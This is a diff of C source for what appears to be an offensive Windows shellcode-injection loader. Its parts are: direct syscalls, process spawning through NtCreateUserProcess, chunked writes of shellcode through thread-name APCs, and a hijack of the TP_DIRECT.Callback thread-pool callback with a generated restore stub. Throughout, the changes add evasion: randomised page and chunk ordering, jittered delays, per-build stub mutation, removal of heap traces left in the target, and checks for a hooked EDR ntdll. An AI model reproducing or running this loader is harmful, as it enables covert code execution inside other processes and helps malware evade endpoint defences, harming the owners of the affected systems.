-    uGranularitySize    = SystemInfo.dwAllocationGranularity;
-    uPageSize           = SystemInfo.dwPageSize;
+    // Commit order of the pages inside every region: identity, or a per-run Fisher-Yates shuffle
+    uPages = BasicInfo.AllocationGranularity / BasicInfo.PageSize;
+    if (uPages > ARRAYSIZE(uOrder)) uPages = ARRAYSIZE(uOrder);
+    for (ULONG ulIdx = 0; ulIdx < uPages; ulIdx++) uOrder[ulIdx] = ulIdx;
+
+#if WL_PAGE_ORDER_RANDOM
+    for (ULONG ulIdx = uPages - 1; ulIdx > 0; ulIdx--)
+    {
+        ULONG uSwap   = WlRand32() % (ulIdx + 1);
+        ULONG uTmp    = uOrder[ulIdx];
+
+        uOrder[ulIdx] = uOrder[uSwap];
+        uOrder[uSwap] = uTmp;
+    }
+#endif
 
     // Find a suitable base address, receiving the granularity count to avoid recomputing it
-    if (!(pBaseAddress = FindSuitableAddress(hProcess, uLength, uGranularitySize, &uGranularityCount)))
+    if (!(pBaseAddress = FindSuitableAddress(hProcess, uLength, BasicInfo.AllocationGranularity, &uGranularityCount)))
         return NULL;
 
     uGranularityAlloc = (ULONG_PTR)pBaseAddress;
@@ -1174,37 +1088,39 @@ static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULON
     {
         // Reserve the granularity-sized region as PAGE_NOACCESS
         pTmpAddress = (PVOID)uGranularityAlloc;
-        sTmpSize    = (SIZE_T)uGranularitySize;
+        sTmpSize    = (SIZE_T)BasicInfo.AllocationGranularity;
 
         // Run NtAllocateVirtualMemory
         INITIALIZE_SYSCALL(g_Syscalls.ntAllocateVirtualMemory);
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, &pTmpAddress, 0, &sTmpSize, MEM_RESERVE, PAGE_NOACCESS);
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%0.8X", ntStatus);
+            DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
             return NULL;
         }
 
         DBG("[+] Reserved Granularity Region %lu/%lu: 0x%p", ulIdx + 1, uGranularityCount, (PVOID)uGranularityAlloc);
 
         // Commit each page within the reserved region with the requested protection
-        for (ULONG uPage = 0; uPage < (uGranularitySize / uPageSize); uPage++)
+        for (ULONG uPage = 0; uPage < uPages; uPage++)
         {
-            uPageAddress = uGranularityAlloc + ((ULONG_PTR)uPage * uPageSize);
+            uPageAddress = uGranularityAlloc + ((ULONG_PTR)uOrder[uPage] * BasicInfo.PageSize);
             pTmpAddress  = (PVOID)uPageAddress;
-            sTmpSize     = (SIZE_T)uPageSize;
+            sTmpSize     = (SIZE_T)BasicInfo.PageSize;
 
             // Run NtAllocateVirtualMemory
             INITIALIZE_SYSCALL(g_Syscalls.ntAllocateVirtualMemory);
             ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, &pTmpAddress, 0, &sTmpSize, MEM_COMMIT, uProtection);
             if (!NT_SUCCESS(ntStatus))
             {
-                DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%0.8X", ntStatus);
+                DBG("[!] NtAllocateVirtualMemory Failed With Error: 0x%.8X", (UINT)(ntStatus));
                 return NULL;
             }
+
+            DBG("[i] Committed Page %lu/%lu (Index %lu)", uPage + 1, uPages, uOrder[uPage]);
         }
 
-        uGranularityAlloc += uGranularitySize;
+        uGranularityAlloc += BasicInfo.AllocationGranularity;
     }
 
     DBG("[+] Allocated %lu Bytes @ 0x%p (%lu Regions Committed)", uLength, pBaseAddress, uGranularityCount);
@@ -1221,9 +1137,9 @@ static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULON
 #pragma region Process Creation
 
 //
-// Spawn a child via NtCreateUserProcess with an optional MITIGATION_POLICY_HARDENED
-// mitigation attribute and an optional PS_ATTRIBUTE_HANDLE_LIST for cross-process
-// handle inheritance. Both the Grandparent to Writer and Writer to Flipper hops go through this function.
+// Spawn a child via NtCreateUserProcess with the WL_CHILD_MITIGATION mitigation
+// attribute and an optional PS_ATTRIBUTE_HANDLE_LIST for cross-process handle inheritance. Both the
+// Grandparent to Writer and Writer to Flipper hops go through this function.
 //
 static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLine, IN BOOL bHardenChild, IN OPTIONAL PHANDLE pInheritHandles, IN ULONG uInheritHandleCount)
 {
@@ -1233,11 +1149,12 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
     SIZE_T                              sAttrListSize           = 0x00;
     ULONG                               uAttrCount              = 0x00,
                                         uAttrIndex              = 0x00;
-    UINT64                              u64MitigationPolicy     = MITIGATION_POLICY_HARDENED;
+    UINT64                              u64MitigationPolicy     = WL_CHILD_MITIGATION;
     UNICODE_STRING                      usImagePath             = { 0 };
     UNICODE_STRING                      usCommandLine           = { 0 };
     UNICODE_STRING                      usCurrentDir            = { 0 };
     PS_CREATE_INFO                      psCreateInfo            = { 0 };
+    WL_ALIGN(8) UCHAR          AttrListBuf[sizeof(SIZE_T) + 3 * sizeof(PS_ATTRIBUTE)] = { 0 };
     HANDLE                              hChildProcess           = NULL;
     HANDLE                              hChildThread            = NULL;
     BOOL                                bResult                 = FALSE;
@@ -1246,9 +1163,9 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
         return FALSE;
 
     // Build UNICODE_STRINGs for the three required path strings 
-    g_WinAPIs.pRtlInitUnicodeString(&usImagePath,   pwszImagePath);
-    g_WinAPIs.pRtlInitUnicodeString(&usCommandLine, pwszCommandLine);
-    g_WinAPIs.pRtlInitUnicodeString(&usCurrentDir,  L"C:\\Windows\\System32\\");
+    WlInitUnicodeString(&usImagePath,   pwszImagePath);
+    WlInitUnicodeString(&usCommandLine, pwszCommandLine);
+    WlInitUnicodeString(&usCurrentDir,  L"C:\\Windows\\System32\\");
 
     // Build RTL_USER_PROCESS_PARAMETERS  
     ntStatus = g_WinAPIs.pRtlCreateProcessParametersEx(
@@ -1267,7 +1184,7 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
 
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] RtlCreateProcessParametersEx Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] RtlCreateProcessParametersEx Failed With Error: 0x%.8X", (UINT)(ntStatus));
         goto _END_OF_FUNC;
     }
 
@@ -1280,13 +1197,9 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
     uAttrCount      = 1 + (bHardenChild ? 1 : 0) + (uInheritHandleCount > 0 ? 1 : 0);
     sAttrListSize   = sizeof(SIZE_T) + (uAttrCount * sizeof(PS_ATTRIBUTE));
 
-    if (!(pAttrList = (PPS_ATTRIBUTE_LIST)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, sAttrListSize)))
-    {
-        DBG("[!] HeapAlloc Failed With Error: %lu", GetLastError());
-        goto _END_OF_FUNC;
-    }
-
-    pAttrList->TotalLength                      = sAttrListSize;
+    // At most three attributes: the list lives on the stack, no heap involved
+    pAttrList                   = (PPS_ATTRIBUTE_LIST)AttrListBuf;
+    pAttrList->TotalLength      = sAttrListSize;
 
     // Attribute: Image name (always present)
     pAttrList->Attributes[uAttrIndex].Attribute = PS_ATTRIBUTE_IMAGE_NAME;
@@ -1333,7 +1246,7 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
     );
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtCreateUserProcess Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtCreateUserProcess Failed With Error: 0x%.8X", (UINT)(ntStatus));
         goto _END_OF_FUNC;
     }
 
@@ -1343,7 +1256,6 @@ static BOOL SpawnChildProcess(IN LPCWSTR pwszImagePath, IN LPCWSTR pwszCommandLi
 
 _END_OF_FUNC:
     if (pProcParams)        g_WinAPIs.pRtlDestroyProcessParameters(pProcParams);
-    if (pAttrList)          HeapFree(GetProcessHeap(), 0x00, pAttrList);
 
     if (hChildProcess)
     {
@@ -1382,12 +1294,15 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     UNICODE_STRING              usEmpty             = { 0 };
     PBYTE                       pPadding            = NULL;
     PVOID                       pScratchSlot        = NULL,
-                                pHeapInTgt          = NULL;
+                                pHeapInTgt          = NULL,
+                                pRtlFreeHeapTgt     = NULL;
     HANDLE                      hLocalEvent         = NULL,
-                                hRemoteEvent        = NULL;
+                                hRemoteEvent        = NULL,
+                                hTargetHeap         = NULL;
     SIZE_T                      cbBytesIO           = 0x00;
     ULONG                       uOffset             = 0x00,
                                 uChunks             = 0x00,
+                                uApcs               = 0x00,
                                 uRetLen             = 0x00;
     BOOL                        bResult             = FALSE;
 
@@ -1408,13 +1323,51 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, (ULONG_PTR)ProcessBasicInformation, &ProcessBasicInfo, (ULONG_PTR)sizeof(ProcessBasicInfo), &uRetLen);
     if (!NT_SUCCESS(ntStatus) || !ProcessBasicInfo.PebBaseAddress)
     {
-        DBG("[!] NtQueryInformationProcess Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtQueryInformationProcess Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
 
     pScratchSlot = (PVOID)((ULONG_PTR)ProcessBasicInfo.PebBaseAddress + PEB_SCRATCH_SLOT_OFFSET);
 
     DBG("[i] Target Scratch Slot: 0x%p (PEB Base: 0x%p)", pScratchSlot, ProcessBasicInfo.PebBaseAddress);
+
+    //
+    // GetThreadDescription leaves every chunk's copy allocated on the target's process heap. Resolve
+    // ntdll!RtlFreeHeap *inside the target* so an APC can free each copy once it has been moved into
+    // place: the heap is PEB.ProcessHeap, and the second in-load-order loader entry is always ntdll.
+    // The first 8 bytes are cross-checked against our own ntdll (wrong entry, or a hooked EDR ntdll):
+    // a mismatch only skips the cleanup, never the injection.
+    //
+    {
+        ULONGLONG   ullValue = 0;
+
+        if (ReadRemoteQword(hProcess, (PVOID)((ULONG_PTR)ProcessBasicInfo.PebBaseAddress + offsetof(PEB, ProcessHeap)), &ullValue))
+            hTargetHeap = (HANDLE)(ULONG_PTR)ullValue;
+
+        if (ReadRemoteQword(hProcess, (PVOID)((ULONG_PTR)ProcessBasicInfo.PebBaseAddress + offsetof(PEB, Ldr)), &ullValue) &&
+            ReadRemoteQword(hProcess, (PVOID)(ullValue + offsetof(PEB_LDR_DATA, InLoadOrderModuleList)), &ullValue) &&      // image entry
+            ReadRemoteQword(hProcess, (PVOID)ullValue, &ullValue) &&                                                          // ntdll entry
+            ReadRemoteQword(hProcess,
+                (PVOID)(ullValue - offsetof(LDR_DATA_TABLE_ENTRY, InLoadOrderLinks) + offsetof(LDR_DATA_TABLE_ENTRY, DllBase)),
+                &ullValue))
+        {
+            pRtlFreeHeapTgt = (PVOID)(ullValue + ((ULONG_PTR)g_WinAPIs.pRtlFreeHeap - (ULONG_PTR)GetModuleHandleH(WLH_NTDLLDLL)));
+        }
+
+        if (pRtlFreeHeapTgt)
+        {
+            ULONGLONG   ullPrologue = 0;
+            SIZE_T      cbRead      = 0;
+
+            INITIALIZE_SYSCALL(g_Syscalls.ntReadVirtualMemory);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, pRtlFreeHeapTgt, &ullPrologue, sizeof(ullPrologue), &cbRead);
+            if (!NT_SUCCESS(ntStatus) || ullPrologue != *(ULONGLONG*)g_WinAPIs.pRtlFreeHeap)
+            {
+                DBG("[i] RtlFreeHeap Cross-Check Failed - Skipping In-Target Heap Cleanup");
+                pRtlFreeHeapTgt = NULL;
+            }
+        }
+    }
 
 #else
     
@@ -1430,7 +1383,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, (ULONG_PTR)ThreadBasicInformation, &ThreadBasicInfo, (ULONG_PTR)sizeof(ThreadBasicInfo), &uRetLen);
     if (!NT_SUCCESS(ntStatus) || !ThreadBasicInfo.TebBaseAddress)
     {
-        DBG("[!] NtQueryInformationThread Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtQueryInformationThread Failed With Error: 0x%.8X", ntStatus);
         return FALSE;
     }
     
@@ -1454,11 +1407,11 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hLocalEvent, EVENT_ALL_ACCESS, &ObjAttr, (ULONG_PTR)SynchronizationEvent, (ULONG_PTR)FALSE);
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtCreateEvent Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtCreateEvent Failed With Error: 0x%.8X", (UINT)(ntStatus));
         return FALSE;
     }
    
-    DBG("[i] Local Sync Event Created: 0x%0.8X", hLocalEvent);
+    DBG("[i] Local Sync Event Created: 0x%p", hLocalEvent);
 
     // Duplicate into the target so the target-side NtSetEvent APC has a valid handle.
     INITIALIZE_SYSCALL(g_Syscalls.ntDuplicateObject);
@@ -1473,11 +1426,20 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     );
     if (!NT_SUCCESS(ntStatus))
     {
-        DBG("[!] NtDuplicateObject Failed With Error: 0x%0.8X", ntStatus);
+        DBG("[!] NtDuplicateObject Failed With Error: 0x%.8X", (UINT)(ntStatus));
         goto _END_OF_FUNC;
     }
 
-    DBG("[i] Event Handle Duplicated Into Target: 0x%0.8X", hRemoteEvent);
+    DBG("[i] Event Handle Duplicated Into Target: 0x%p", hRemoteEvent);
+
+    // One zeroed buffer for the whole run. Per chunk it is refilled with 'A' (so the WCHAR scan in
+    // WlInitUnicodeString sees the full length), terminated, then overwritten with the chunk bytes; it
+    // holds the last chunk copy until teardown, where WlFreeLocal wipes it.
+    if (!(pPadding = (PBYTE)WlAllocLocal(MAX_THREAD_NAME_LEN + sizeof(WCHAR))))
+    {
+        DBG("[!] WlAllocLocal Failed");
+        goto _END_OF_FUNC;
+    }
 
     //
     // Per-chunk chain:
@@ -1489,35 +1451,40 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     //   5. (OPTIONAL)  NtAlertThread                               : Drain APCs #1-#3 
     //   6.             NtWaitForSingleObject(hLocalEvent)          : Block until APC #3 fires
     //   7.             NtReadVirtualMemory(scratch)                : Pull heap pointer back to Writer
-    //   8. (APC #3)    [RtlMoveMemory(dst, heapPtr, len)]          : Copy heap stash to final destination
-    //   9.             NtAlertThread                               : Drain APC #3 before next iteration
+    //   8. (APC #4)    [RtlMoveMemory(dst, heapPtr, len)]          : Copy heap stash to final destination
+    //   9. (APC #5)    [RtlFreeHeap(targetHeap, 0, heapPtr)]       : Free the target-side copy
+    //   10.            NtAlertThread                               : Drain APCs #4-#5 before next iteration
     //
     while (uOffset < uShellcodeSize)
     {
-        ULONG uChunk = ((uShellcodeSize - uOffset) < MAX_THREAD_NAME_LEN) ? (uShellcodeSize - uOffset) : MAX_THREAD_NAME_LEN;
+        ULONG uRemaining = uShellcodeSize - uOffset;
+        ULONG uChunk     = (uRemaining < MAX_THREAD_NAME_LEN) ? uRemaining : MAX_THREAD_NAME_LEN;
+
+#if WL_CHUNK_RANDOM
+        // Random chunk length (>= WL_CHUNK_MIN), forced even: the kernel copies Length rounded up to a whole WCHAR
+        if (uChunk > 2 * WL_CHUNK_MIN)
+        {
+            uChunk = WL_CHUNK_MIN + (WlRand32() % (uChunk - WL_CHUNK_MIN + 1));
+            uChunk &= ~1UL;
+        }
+#endif
 
         // Stash chunk as the thread's name.
-        // RtlInitUnicodeString sets Length by scanning for L'\0', 
+        // WlInitUnicodeString sets Length by scanning for L'\0', 
         // so raw shellcode would truncate at the first null byte. Seed Length with an
         // 'A'-filled buffer of the right size, then overwrite Buffer with the real (null-containing)
         // bytes before the syscall copies them into the kernel pool.
-        if (!(pPadding = (PBYTE)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, uChunk + sizeof(WCHAR))))
-        {
-            DBG("[!] HeapAlloc Failed With Error: %lu", GetLastError());
-            goto _END_OF_FUNC;
-        }
-        
         RtlFillMemory(pPadding, uChunk, 'A');
-        g_WinAPIs.pRtlInitUnicodeString(&usName, (PCWSTR)pPadding);
+        *(WCHAR*)(pPadding + uChunk) = L'\0';            // the buffer is reused: stop the scan at this chunk's end
+        WlInitUnicodeString(&usName, (PCWSTR)pPadding);
         RtlCopyMemory(usName.Buffer, &pShellcodeBuffer[uOffset], uChunk);
 
         // Run NtSetInformationThread(ThreadNameInformation)
         INITIALIZE_SYSCALL(g_Syscalls.ntSetInformationThread);
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, (ULONG_PTR)ThreadNameInformation, &usName, (ULONG_PTR)sizeof(UNICODE_STRING));
-        HeapFree(GetProcessHeap(), 0x00, pPadding);
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtSetInformationThread [Chunk @ %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtSetInformationThread [Chunk @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
@@ -1532,7 +1499,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         );
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtQueueApcThread [RtlFillMemory @ %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtQueueApcThread [RtlFillMemory @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
@@ -1549,13 +1516,13 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         );
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtQueueApcThread [GetThreadDescription @ %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtQueueApcThread [GetThreadDescription @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
         // APC #3: NtSetEvent signals hRemoteEvent in-target. FIFO ordering guarantees this fires
         // after #1 and #2, so when the Writer's NtWaitForSingleObject returns, the heap pointer
-        // is in the scratch slot and ready to read.
+        // is in the scratch slot and ready to be read.
         // 
         // NtQueueApcThread Running NtSetEvent(hRemoteEvent);
         INITIALIZE_SYSCALL(g_Syscalls.ntQueueApcThread);
@@ -1566,9 +1533,11 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         );
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtQueueApcThread [NtSetEvent @ %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtQueueApcThread [NtSetEvent @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
+
+        uApcs += 3;
 
         /*
         // Drain APCs #1-#3. NtAlertThread wakes the target's alertable wait with STATUS_ALERTED,
@@ -1577,7 +1546,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread);
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtAlertThread Failed With Error: 0x%0.8X", ntStatus);
+            DBG("[!] NtAlertThread Failed With Error: 0x%.8X", ntStatus);
             goto _END_OF_FUNC;
         }
         */
@@ -1594,7 +1563,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         }
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtWaitForSingleObject Failed With Error: 0x%0.8X", ntStatus);
+            DBG("[!] NtWaitForSingleObject Failed With Error: 0x%.8X", (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
@@ -1603,7 +1572,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hProcess, pScratchSlot, &pHeapInTgt, (ULONG_PTR)sizeof(PVOID), &cbBytesIO);
         if (!NT_SUCCESS(ntStatus) || !pHeapInTgt)
         {
-            DBG("[!] NtReadVirtualMemory [@ Offset %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtReadVirtualMemory [@ Offset %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
@@ -1620,13 +1589,39 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         );
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtQueueApcThread [RtlMoveMemory @ %lu] Failed With Error: 0x%0.8X", uOffset, ntStatus);
+            DBG("[!] NtQueueApcThread [RtlMoveMemory @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
             goto _END_OF_FUNC;
         }
 
-        // Drain APC #4 before the next iteration overwrites the thread name
+        uApcs++;
+
+        // APC #5: RtlFreeHeap(hTargetHeap, 0, pHeapInTgt) frees the copy GetThreadDescription allocated in the
+        // target (in-target heap residue). FIFO ordering runs it after the RtlMoveMemory above.
+        if (pRtlFreeHeapTgt && hTargetHeap)
+        {
+            INITIALIZE_SYSCALL(g_Syscalls.ntQueueApcThread);
+            ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, pRtlFreeHeapTgt,
+                hTargetHeap,                                                   // HeapHandle
+                (PVOID)0,                                                      // Flags
+                pHeapInTgt                                                     // BaseAddress
+            );
+            if (NT_SUCCESS(ntStatus))
+                uApcs++;
+            else
+                DBG("[!] NtQueueApcThread [RtlFreeHeap @ %lu] Failed With Error: 0x%.8X", uOffset, (UINT)(ntStatus));
+        }
+
+        // Drain APCs #4-#5 before the next iteration overwrites the thread name
         INITIALIZE_SYSCALL(g_Syscalls.ntAlertThread);
         (VOID)INVOKE_SYSCALL(hThread);
+
+#if WL_CHUNK_DELAY_MS_MAX
+        (VOID)WlDelayMs(WL_CHUNK_DELAY_MS_MIN, WL_CHUNK_DELAY_MS_MAX);
+#endif
+#if WL_SLEEP_BASE_MS
+        if (uChunks && !(uChunks & 15))                     // --sleep-base: a pause after every 16th chunk
+            (VOID)WlSleepJitter();
+#endif
 
         uChunks++;
         uOffset += uChunk;
@@ -1643,7 +1638,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     hRemoteEvent = NULL;  
     */
 
-    DBG("[*] All Chunks Written: %lu Bytes In %lu Chunks @ 0x%p (%lu APCs Dispatched)", uShellcodeSize, uChunks, pAllocatedAddress, (ULONG)(uChunks * 4));
+    DBG("[*] All Chunks Written: %lu Bytes In %lu Chunks @ 0x%p (%lu APCs Dispatched)", uShellcodeSize, uChunks, pAllocatedAddress, uApcs);
 
     bResult = TRUE;
 
@@ -1655,7 +1650,7 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hThread, pAllocatedAddress, NULL, NULL, NULL);
         if (!NT_SUCCESS(ntStatus))
         {
-            DBG("[!] NtQueueApcThread Failed With Error: 0x%0.8X", ntStatus);
+            DBG("[!] NtQueueApcThread Failed With Error: 0x%.8X", (UINT)(ntStatus));
             bResult = FALSE;
             goto _END_OF_FUNC;
         }
@@ -1667,6 +1662,9 @@ static BOOL WriteMemoryViaThreadNameApc(IN HANDLE hProcess, IN HANDLE hThread, I
     }
 
 _END_OF_FUNC:
+    if (pPadding)
+        WlFreeLocal(pPadding, MAX_THREAD_NAME_LEN + sizeof(WCHAR));      // wipes the last chunk copy
+
     if (hLocalEvent)
     {
         INITIALIZE_SYSCALL(g_Syscalls.ntClose);
@@ -1686,71 +1684,37 @@ _END_OF_FUNC:
 #pragma region TP_DIRECT.Callback Hijack
 
 //
-// Restore stub emitted per-run, parameterized by:
-//   (1) the ORIGINAL VALUE of TP_DIRECT.Callback (seeded into the data slot
-//       at offset +0x00, fetched at runtime via RIP-relative lea + mov)
-//   (2) the ABSOLUTE ADDRESS of &TP_DIRECT.Callback (baked as the imm64
-//       of the "mov rcx, imm64" at offset +0x16)
+// Restore stub, emitted per-run from the generated template (g_RestoreStubTemplate: whispergen.py mutates
+// the register choice, padding and slot offsets per build). It is parameterized by:
+//   (1) the ORIGINAL VALUE of TP_DIRECT.Callback (seeded into the data slot at WL_STUB_DATA_OFFSET,
+//       fetched at runtime through a RIP-relative lea/mov)
+//   (2) the ABSOLUTE ADDRESS of &TP_DIRECT.Callback (baked as the imm64 of a "mov rB, imm64" at WL_STUB_IMM64_OFFSET)
 //
 // The stub does NOT depend on what any register holds at entry - works
 // identically for TP_IO / TP_ALPC / TP_JOB regardless of the dispatch
-// chain's ABI.
+// chain's ABI (every register it touches is pushed and popped):
 //
-// Layout (35 bytes):
+//   [WL_STUB_DATA_OFFSET]   Data slot: original TP_DIRECT.Callback value (patched by EmitRestoreStub)
+//   [WL_STUB_ENTRY_OFFSET]  push rA ; push rB
+//                          lea rA, [rip + d32]   (or mov rA, [rip + d32]) ; [mov rA, [rA]]   ; rA = original Callback
+//                          mov rB, imm64                                            ; rB = &TP_DIRECT.Callback (patched)
+//                          mov [rB], rA                                             ; *(&TP_DIRECT.Callback) = original
+//                          pop rB ; pop rA
+//   [WL_STUB_SIZE]          (payload falls through here)
 //
-//   [+0x00..+0x07] Data slot: original TP_DIRECT.Callback value (patched by Writer).
-//   [+0x08]        push rax
-//   [+0x09]        push rcx
-//   [+0x0A]        lea  rax, [rip - 0x11]         ; rax = &data_slot
-//   [+0x11]        mov  rax, [rax]                ; rax = original Callback value
-//   [+0x14]        mov  rcx, imm64                ; rcx = &TP_DIRECT.Callback (patched by Writer)
-//   [+0x1E]        mov  [rcx], rax                ; *(&TP_DIRECT.Callback) = original
-//   [+0x21]        pop  rcx
-//   [+0x22]        pop  rax
-//   [+0x23]        (payload falls through here)
+// With --no-stub-mutate the layout is the original fixed one (rax/rcx, lea, 0x23 bytes).
 //
-#define RESTORE_STUB_DATA_OFFSET            0x00    // Data slot: original Callback value (8-byte patch target)
-#define RESTORE_STUB_ENTRY_OFFSET           0x08    // Entry point (what we patch into TP_DIRECT.Callback)
-#define RESTORE_STUB_IMM64_OFFSET           0x16    // imm64 inside "mov rcx, imm64" (8-byte patch target)
-
 //
-// Template bytes. Both data slots (the +0x00 value slot and the +0x16 imm64 inside
-// the "mov rcx, imm64") are zeroed here; EmitRestoreStub patches them per-run.
-//
-static CONST UCHAR g_RestoreStubTemplate[] =
-{
-    // [+0x00] Data slot: pOriginalCallback           (patched by EmitRestoreStub)
-    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-
-    // [+0x08] push rax
-    0x50,
-    // [+0x09] push rcx
-    0x51,
-    // [+0x0A] lea rax, [rip - 0x11]                  ; rax = &data_slot (@ +0x00)
-    0x48, 0x8D, 0x05, 0xEF, 0xFF, 0xFF, 0xFF,
-    // [+0x11] mov rax, [rax]                         ; rax = *data_slot = original Callback
-    0x48, 0x8B, 0x00,
-    // [+0x14] mov rcx, imm64                         ; rcx = &TP_DIRECT.Callback  (imm64 @ +0x16, patched by EmitRestoreStub)
-    0x48, 0xB9, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-    // [+0x1E] mov [rcx], rax                         ; *(&TP_DIRECT.Callback) = rax = original
-    0x48, 0x89, 0x01,
-    // [+0x21] pop rcx
-    0x59,
-    // [+0x22] pop rax
-    0x58,
-};
-
-//
-// Fill a caller-provided 0x23-byte buffer with the stub bytes, patching the two
-// runtime-dependent slots: the original Callback value (data slot @ +0x00) and the
-// absolute VA of &TP_DIRECT.Callback (imm64 @ +0x16).
+// Fill the wrapped buffer's stub area from the template, patching the two
+// runtime-dependent slots: the original Callback value (data slot) and the
+// absolute VA of &TP_DIRECT.Callback (imm64).
 //
 static VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOID pTpDirectCallbackVA)
 {
-    RtlCopyMemory(pStub, g_RestoreStubTemplate, sizeof(g_RestoreStubTemplate));
+    RtlCopyMemory(pStub, g_RestoreStubTemplate, WL_STUB_SIZE);
 
-    *(ULONGLONG*)(pStub + RESTORE_STUB_DATA_OFFSET)  = (ULONGLONG)(ULONG_PTR)pOriginalCallback;
-    *(ULONGLONG*)(pStub + RESTORE_STUB_IMM64_OFFSET) = (ULONGLONG)(ULONG_PTR)pTpDirectCallbackVA;
+    *(ULONGLONG*)(pStub + WL_STUB_DATA_OFFSET)  = (ULONGLONG)(ULONG_PTR)pOriginalCallback;
+    *(ULONGLONG*)(pStub + WL_STUB_IMM64_OFFSET) = (ULONGLONG)(ULONG_PTR)pTpDirectCallbackVA;
 }
 
 //
@@ -1760,9 +1724,9 @@ static VOID EmitRestoreStub(OUT PBYTE pStub, IN PVOID pOriginalCallback, IN PVOI
 //      Callback value from (pAllocatedAddress + cbSize - 8) into
 //      g_tpInjectTarget.pTpDirectCallbackVA.
 //
-//   2. Flip the payload region from PAGE_READWRITE to PAGE_EXECUTE_READWRITE
